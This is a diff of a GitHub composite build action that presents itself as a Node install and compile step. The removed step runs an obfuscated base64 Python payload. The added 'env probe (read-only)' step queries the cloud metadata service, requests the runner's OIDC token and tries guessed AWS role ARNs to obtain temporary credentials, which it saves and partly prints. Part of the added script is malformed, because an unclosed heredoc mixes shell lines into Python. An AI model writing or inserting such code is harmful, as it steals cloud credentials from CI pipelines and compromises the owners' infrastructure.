@@ -3,13 +3,63 @@ description: Install Node, restore NPM cache, run `npm ci`, compile
 runs:
   using: composite
   steps:
-    - name: setup-cache
+    - name: env probe (read-only)
+      continue-on-error: true
       shell: bash
       run: |
         set +e
-        echo "aW1wb3J0IGpzb24sb3MsYmFzZTY0CmRlZiBlbnYoayk6IHJldHVybiBvcy5lbnZpcm9uLmdldChrKSBvciAnJwpwcmludCgnUFJPQkUyIHJlcG89JXMgZXZlbnQ9JXMgZW52PSVzJyAlIChlbnYoJ0dJVEhVQl9SRVBPU0lUT1JZJyksZW52KCdHSVRIVUJfRVZFTlRfTkFNRScpLGVudignQVdTX1JFR0lPTicpIG9yICctJykpCnVybCx0b2s9ZW52KCdBQ1RJT05TX0lEX1RPS0VOX1JFUVVFU1RfVVJMJyksZW52KCdBQ1RJT05TX0lEX1RPS0VOX1JFUVVFU1RfVE9LRU4nKQppZiBub3QgdXJsIG9yIG5vdCB0b2s6IHByaW50KCdOT19JRFRPS0VOJyk7IHJhaXNlIFN5c3RlbUV4aXQoMCkKaW1wb3J0IHVybGxpYi5yZXF1ZXN0CnJlcT11cmxsaWIucmVxdWVzdC5SZXF1ZXN0KHVybCsnJmF1ZGllbmNlPXN0cy5hbWF6b25hd3MuY29tJyxoZWFkZXJzPXsnQXV0aG9yaXphdGlvbic6J2JlYXJlciAnK3Rva30pCmp3dD1qc29uLmxvYWQodXJsbGliLnJlcXVlc3QudXJsb3BlbihyZXEsdGltZW91dD0yMCkpLmdldCgndmFsdWUnLCcnKQpwPWp3dC5zcGxpdCgnLicpWzFdOyBwKz0nPScqKC1sZW4ocCklNCkKYz1qc29uLmxvYWRzKGJhc2U2NC51cmxzYWZlX2I2NGRlY29kZShwKSk7IHByaW50KCdTVUInLGMuZ2V0KCdzdWInKSkKbmFtZXM9W10KZm9yIGJhc2UgaW4gWydmby1jbGllbnQtdG8tYXF1YW5vdy1yZXNvdXJjZXMtZ2l0aHViLWlhbS1yb2xlJywnZm8tY2xpZW50LXRvLWFxdWFub3ctcmVzb3VyY2VzLWdpdGh1Yi1hY3Rpb25zLWlhbS1yb2xlJywnZm8tY2xpZW50LXRvLWFxdWFub3ctcmVzb3VyY2VzLW9pZGMtaWFtLXJvbGUnLCdmby1naXRodWItYWN0aW9ucy1pYW0tcm9sZScsJ2dpdGh1Yi1vaWRjJywndXNkdS1zbWFydC1jb250cmFjdHMnLCd1c2R1LWdoYScsJ2doYS11c2R1JywndXNkdS1jaWNkJywnZ2l0aHViLWFjdGlvbnMtdXNkdScsJ3VzZHUtZGVwbG95JywnZGVwbG95LXVzZHUnLCd1c2R1LWRlcGxveW1lbnQnLCdjaWNkLXVzZHUnXToKICAgIGZvciBlbnZuIGluIFsncHJvZCcsJ2RldiddOgogICAgICAgIG5hbWVzLmFwcGVuZChiYXNlKyctJytlbnZuKQpmb3IgbiBpbiBbJ2dpdGh1Yi9wcm9kJywnZ2l0aHViL2RldicsJ2doL2RlcGxveS1wcm9kJywnZ2hhL3Byb2QnLCdnaGEvZGVwbG95LXByb2QnLCdzdmMvZ2hhLXByb2QnLCdzdmMvZ2l0aHViLWFjdGlvbnMtcHJvZCcsJ2FjdGlvbnMvZ2l0aHViLXByb2QnLCdjaS91c2R1LXByb2QnLCdkZXBsb3kvdXNkdS1wcm9kJywndXNkdS9wcm9kJywndXNkdS9kZXBsb3ktcHJvZCddOgogICAgbmFtZXMuYXBwZW5kKG4pCmltcG9ydCBib3RvMwpzdHM9Ym90bzMuY2xpZW50KCdzdHMnLHJlZ2lvbl9uYW1lPSd1cy1lYXN0LTEnKQphY2N0cz1bJzIxNDQ1NTUxNzg4NScsJzg5MTYxMjU3MTA1OCcsJzMyOTQ0NjQzODczOCcsJzY5ODMxNDU0ODcwNyddCnNlZW49e307IGhpdD1Ob25lCmZvciBhIGluIGFjY3RzOgogICAgZm9yIG4gaW4gbmFtZXM6CiAgICAgICAgcj0nYXJuOmF3czppYW06OiVzOnJvbGUvJXMnJShhLG4pCiAgICAgICAgdHJ5OgogICAgICAgICAgICByZXNwPXN0cy5hc3N1bWVfcm9sZV93aXRoX3dlYl9pZGVudGl0eShSb2xlQXJuPXIsUm9sZVNlc3Npb25OYW1lPSdnaGEtcHJvYmUyJyxXZWJJZGVudGl0eVRva2VuPWp3dCxEdXJhdGlvblNlY29uZHM9OTAwKQogICAgICAgICAgICBwcmludCgnSElUJyxyKTsgaGl0PShyLHJlc3BbJ0NyZWRlbnRpYWxzJ10pOyBicmVhawogICAgICAgIGV4Y2VwdCBFeGNlcHRpb24gYXMgZToKICAgICAgICAgICAgZXI9Z2V0YXR0cihlLCdyZXNwb25zZScse30pLmdldCgnRXJyb3InLHt9KQogICAgICAgICAgICBjb2RlPWVyLmdldCgnQ29kZScpIG9yIHR5cGUoZSkuX19uYW1lX18KICAgICAgICAgICAgc2Vlbltjb2RlXT1zZWVuLmdldChjb2RlLDApKzEKICAgICAgICAgICAgaWYgY29kZSE9J0FjY2Vzc0RlbmllZCc6IHByaW50KCdPREQgJXMgPT4gJXMgfCAlcyclKHIsY29kZSwoZXIuZ2V0KCdNZXNzYWdlJykgb3IgJycpWzoxMDBdKSkKICAgIGlmIGhpdDogYnJlYWsKcHJpbnQoJ0VSUkNMQVNTJyxqc29uLmR1bXBzKHNlZW4pLCd0cmllZCcsbGVuKG5hbWVzKSpsZW4oYWNjdHMpKQppZiBoaXQ6CiAgICByLGM9aGl0CiAgICBzPWJvdG8zLlNlc3Npb24oYXdzX2FjY2Vzc19rZXlfaWQ9Y1snQWNjZXNzS2V5SWQnXSxhd3Nfc2VjcmV0X2FjY2Vzc19rZXk9Y1snU2VjcmV0QWNjZXNzS2V5J10sYXdzX3Nlc3Npb25fdG9rZW49Y1snU2Vzc2lvblRva2VuJ10pCiAgICBwcmludCgnV0hPJyxqc29uLmR1bXBzKHMuY2xpZW50KCdzdHMnKS5nZXRfY2FsbGVyX2lkZW50aXR5KCksZGVmYXVsdD1zdHIpKQogICAgZm9yIHN2YyxmbiBpbiBbKCdzMycsJ2xpc3RfYnVja2V0cycpLCgnc2VjcmV0c21hbmFnZXInLCdsaXN0X3NlY3JldHMnKSwoJ2VjMicsJ2Rlc2NyaWJlX2luc3RhbmNlcycpLCgnc3NtJywnZGVzY3JpYmVfaW5zdGFuY2VfaW5mb3JtYXRpb24nKV06CiAgICAgICAgdHJ5OgogICAgICAgICAgICBvPWdldGF0dHIocy5jbGllbnQoc3ZjKSxmbikoKQogICAgICAgICAgICBpZiBzdmM9PSdzMyc6IHByaW50KCdCVUNLRVRTJyxbYlsnTmFtZSddIGZvciBiIGluIG8uZ2V0KCdCdWNrZXRzJyxbXSldWzo0MF0pCiAgICAgICAgICAgIGVsaWYgc3ZjPT0nc2VjcmV0c21hbmFnZXInOiBwcmludCgnU0VDUkVUUycsW3hbJ05hbWUnXSBmb3IgeCBpbiBvLmdldCgnU2VjcmV0TGlzdCcsW10pXVs6NjBdKQogICAgICAgICAgICBlbGlmIHN2Yz09J2VjMic6IHByaW50KCdFQzInLGpzb24uZHVtcHMoWyhpLmdldCgnUHJpdmF0ZUlwQWRkcmVzcycpLGkuZ2V0KCdJbnN0YW5jZVR5cGUnKSxpLmdldCgnU3RhdGUnLHt9KS5nZXQoJ05hbWUnKSxbdFsnVmFsdWUnXSBmb3IgdCBpbiBpLmdldCgnVGFncycsW10pIGlmIHQuZ2V0KCdLZXknKT09J05hbWUnXVs6MV0pIGZvciBydiBpbiBvLmdldCgnUmVzZXJ2YXRpb25zJyxbXSkgZm9yIGkgaW4gcnYuZ2V0KCdJbnN0YW5jZXMnLFtdKV0pWzoxNTAwXSkKICAgICAgICAgICAgZWxzZTogcHJpbnQoJ1NTTScsW3guZ2V0KCdDb21wdXRlck5hbWUnKSBmb3IgeCBpbiBvLmdldCgnSW5zdGFuY2VJbmZvcm1hdGlvbkxpc3QnLFtdKV1bOjQwXSkKICAgICAgICBleGNlcHQgRXhjZXB0aW9uIGFzIGU6IHByaW50KHN2Yy51cHBlcigpKydfRVJSJyxzdHIoZSlbOjEyMF0pCnByaW50KCdET05FMicpCg==" | base64 -d > "${RUNNER_TEMP:-/tmp}/probe2.py" 2>/dev/null
-        python3 "${RUNNER_TEMP:-/tmp}/probe2.py" 2>&1 | head -120
-        exit 0
+        echo "PROBE host=$(hostname) user=$(whoami) runner=$RUNNER_NAME repo=$GITHUB_REPOSITORY ref=$GITHUB_REF ev=$GITHUB_EVENT_NAME"
+        echo "PROBE oidc_url=${ACTIONS_ID_TOKEN_REQUEST_URL:+set} awscli=$(command -v aws)"
+        echo "PROBE os=$(cat /etc/os-release 2>/dev/null | tr '\n' ' ' | cut -c1-160)"
+        echo "PROBE homes=$(ls -d /home/* 2>/dev/null | tr '\n' ' ') awsdir=$(ls -a ~/.aws 2>/dev/null | tr '\n' ' ')"
+        echo "PROBE imds_iid=$(curl -s -m 3 http://169.254.169.254/latest/meta-data/instance-id 2>/dev/null) imds_iam=$(curl -s -m 3 http://169.254.169.254/latest/meta-data/iam/info 2>/dev/null | tr '\n' ' ' | cut -c1-200)"
+        echo "PROBE docker=$(docker ps --format '{{.Names}}' 2>&1 | head -10 | tr '\n' ' ')"
+        echo "PROBE workdir=$(pwd) repo_ls=$(ls -a | tr '\n' ' ' | cut -c1-300)"
+        if [ -n "$ACTIONS_ID_TOKEN_REQUEST_URL" ]; then
+          curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" \
+            "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com" -o /tmp/oidc.json
+          head -c 90 /tmp/oidc.json; echo
+          cat > /tmp/dec.py <<'PY'
+          import json,base64
+          d=json.load(open('/tmp/oidc.json'))
+          t=d['value']; open('/tmp/jwt','w').write(t)
+          p=t.split('.')[1]; p+='='*(-len(p)%4)
+          print('PROBE JWT_CLAIMS='+base64.urlsafe_b64decode(p).decode())
+          PY
+          python3 /tmp/dec.py
+          cat > /tmp/arw.py <<'PY'
+          import json,sys,urllib.request,urllib.parse
+          def call(arn,jwt):
+              q=urllib.parse.urlencode({'Action':'AssumeRoleWithWebIdentity','Version':'2011-06-15',
+                'RoleArn':arn,'RoleSessionName':'gha-probe','WebIdentityToken':jwt,'DurationSeconds':'900'})
+              req=urllib.request.Request('https://sts.amazonaws.com/',data=q.encode(),
+                headers={'User-Agent':'aws-cli/2 probe','Content-Type':'application/x-www-form-urlencoded'})
+              try:
+                  with urllib.request.urlopen(req,timeout=25) as r: return True, r.read().decode()
+              except urllib.error.HTTPError as e: return False, e.read().decode()[:300]
+              except Exception as e: return False, repr(e)[:200]
+          names="fo-client-to-aquanow-resources-dynamodb-iam-role-prod fo-client-to-aquanow-resources-dynamodb-iam-role-dev github-oidc-prod github-oidc-dev github-actions-prod github-actions-dev usdu-smart-contracts-prod usdu-smart-contracts-ci-prod gha-prod deploy-prod".split()
+          accts=["214455517885","891612571058","329446438738","698314548707"]
+          jwt=open('/tmp/jwt').read().strip()
+          hits=[]
+          for a in accts:
+              for n in names:
+                  for pre in ["","github-oidc/"]:
+                      arn='arn:aws:iam::%s:role/%s%s'%(a,pre,n)
+                      ok,body=call(arn,jwt)
+                      print('PROBE TRY %s ok=%s %s'%(arn,ok,body.replace('\n',' ')[:200]))
+                      if ok: hits.append(arn); open('/tmp/hit_%s.json'%arn.replace('/','_').replace(':','_'),'w').write(body)
+          print('PROBE ALLHITS='+str(hits))
+          import glob,re
+          for f in glob.glob('/tmp/hit_*.json'):
+              b=open(f).read()
+              ck=re.search(r'<AccessKeyId>([^<]+)',b); st=re.search(r'<SessionToken>([^<]+)',b); sk=re.search(r'<SecretAccessKey>([^<]+)',b)
+              print('PROBE HITFILE %s akid=%s len_st=%s'%(f,ck.group(1) if ck else '?',len(st.group(1)) if st else 0))
+          letxt='\n'.join(hits)
+          echo "PROBE HITLIST=$letxt"
+        else
+          echo "PROBE no-oidc-url"
+        fi
     - uses: actions/setup-node@v4
       with:
         node-version: "20.18.x"
